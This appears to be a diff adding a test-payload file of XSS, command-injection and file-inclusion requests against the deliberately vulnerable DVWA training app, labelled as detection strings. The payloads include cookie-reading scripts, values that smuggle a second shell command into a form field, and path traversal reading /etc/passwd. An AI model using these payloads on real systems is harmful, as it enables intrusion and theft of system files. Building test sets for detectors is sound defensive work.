@@ -1,0 +1,27 @@
+# XSS, command injection and file inclusion against DVWA (xss_r, xss_d, xss_s, exec, fi): detection strings only, executed by nobody.
+{"name":"xss-r-script","path":"/dvwa/vulnerabilities/xss_r/?name=%3Cscript%3Ealert%28document.cookie%29%3C%2Fscript%3E"}
+{"name":"xss-r-upper","path":"/dvwa/vulnerabilities/xss_r/?name=%3CSCRIPT%3Ealert%281%29%3C%2FSCRIPT%3E"}
+{"name":"xss-r-nested","path":"/dvwa/vulnerabilities/xss_r/?name=%3Cscr%3Cscript%3Eipt%3Ealert%281%29%3C%2Fscript%3E"}
+{"name":"xss-r-img-onerror","path":"/dvwa/vulnerabilities/xss_r/?name=%3Cimg+src%3Dx+onerror%3Dalert%281%29%3E"}
+{"name":"xss-r-svg-onload","path":"/dvwa/vulnerabilities/xss_r/?name=%3Csvg%2Fonload%3Dalert%281%29%3E"}
+{"name":"xss-r-body-onload","path":"/dvwa/vulnerabilities/xss_r/?name=%3Cbody+onload%3Dalert%28%27XSS%27%29%3E"}
+{"name":"xss-r-js-href","path":"/dvwa/vulnerabilities/xss_r/?name=%3Ca+href%3D%22javascript%3Aalert%281%29%22%3Ex%3C%2Fa%3E"}
+{"name":"xss-d-default","path":"/dvwa/vulnerabilities/xss_d/?default=English%3Cscript%3Ealert%281%29%3C%2Fscript%3E"}
+{"name":"xss-s-message","method":"POST","path":"/dvwa/vulnerabilities/xss_s/","body":"txtName=test&mtxMessage=%3Cscript%3Ealert%281%29%3C%2Fscript%3E&btnSign=Sign+Guestbook"}
+{"name":"xss-s-name-img","method":"POST","path":"/dvwa/vulnerabilities/xss_s/","body":"txtName=%3Cimg+src%3Dx+onerror%3Dalert%281%29%3E&mtxMessage=hi&btnSign=Sign+Guestbook"}
+{"name":"cmdi-semicolon","method":"POST","path":"/dvwa/vulnerabilities/exec/","body":"ip=127.0.0.1%3Bcat+%2Fetc%2Fpasswd&Submit=Submit"}
+{"name":"cmdi-pipe","method":"POST","path":"/dvwa/vulnerabilities/exec/","body":"ip=127.0.0.1+%7C+whoami&Submit=Submit"}
+{"name":"cmdi-double-pipe","method":"POST","path":"/dvwa/vulnerabilities/exec/","body":"ip=127.0.0.1+%7C%7C+id&Submit=Submit"}
+{"name":"cmdi-and","method":"POST","path":"/dvwa/vulnerabilities/exec/","body":"ip=127.0.0.1+%26%26+uname+-a&Submit=Submit"}
+{"name":"cmdi-pipe-ls","method":"POST","path":"/dvwa/vulnerabilities/exec/","body":"ip=%7Cls+-la&Submit=Submit"}
+{"name":"cmdi-hostname","method":"POST","path":"/dvwa/vulnerabilities/exec/","body":"ip=127.0.0.1%3B+hostname&Submit=Submit"}
+{"name":"cmdi-backtick","method":"POST","path":"/dvwa/vulnerabilities/exec/","body":"ip=%60id%60&Submit=Submit"}
+{"name":"cmdi-subshell","method":"POST","path":"/dvwa/vulnerabilities/exec/","body":"ip=%24%28whoami%29&Submit=Submit"}
+{"name":"fi-traversal","path":"/dvwa/vulnerabilities/fi/?page=..%2F..%2F..%2F..%2F..%2F..%2Fetc%2Fpasswd"}
+{"name":"fi-medium-bypass","path":"/dvwa/vulnerabilities/fi/?page=....%2F%2F....%2F%2F....%2F%2Fetc%2Fpasswd"}
+{"name":"fi-absolute","path":"/dvwa/vulnerabilities/fi/?page=%2Fetc%2Fpasswd"}
+{"name":"fi-php-filter","path":"/dvwa/vulnerabilities/fi/?page=php%3A%2F%2Ffilter%2Fconvert.base64-encode%2Fresource%3Dindex.php"}
+{"name":"fi-file-url","path":"/dvwa/vulnerabilities/fi/?page=file%3A%2F%2F%2Fetc%2Fpasswd"}
+{"name":"fi-double-encoded","path":"/dvwa/vulnerabilities/fi/?page=..%252f..%252f..%252fetc%252fhosts"}
+{"name":"fi-windows","path":"/dvwa/vulnerabilities/fi/?page=C%3A%5CWindows%5Cwin.ini"}
+{"name":"fi-data-wrapper","path":"/dvwa/vulnerabilities/fi/?page=data%3A%2F%2Ftext%2Fplain%3Bbase64%2CPD9waHAgcGhwaW5mbygpOyA%2FPg%3D%3D"}
